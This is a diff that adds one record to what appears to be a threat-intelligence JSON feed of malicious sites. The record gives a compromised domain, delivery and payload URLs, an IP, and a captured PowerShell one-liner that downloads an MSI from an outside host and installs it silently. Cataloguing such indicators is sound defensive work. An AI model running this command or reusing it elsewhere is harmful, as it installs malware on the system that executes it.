@@ -1376,5 +1376,25 @@
     ],
     "ReportId": "cmxp1xp8u17sw0omlc9dakf86",
     "ScannedAt": "2026-12-15T18:45:33.401000+00:00"
+  },
+  {
+    "UrlDomain": "mashanova.com",
+    "DeliveryUrl": [
+      "ter.megerebete.click",
+      "1trues.com"
+    ],
+    "PayloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "IP": [
+      "160.153.0.32"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "ReportId": "cmxp6olul18450omllxe23ryb",
+    "ScannedAt": "2026-12-15T20:58:27.142000+00:00"
   }
 ]
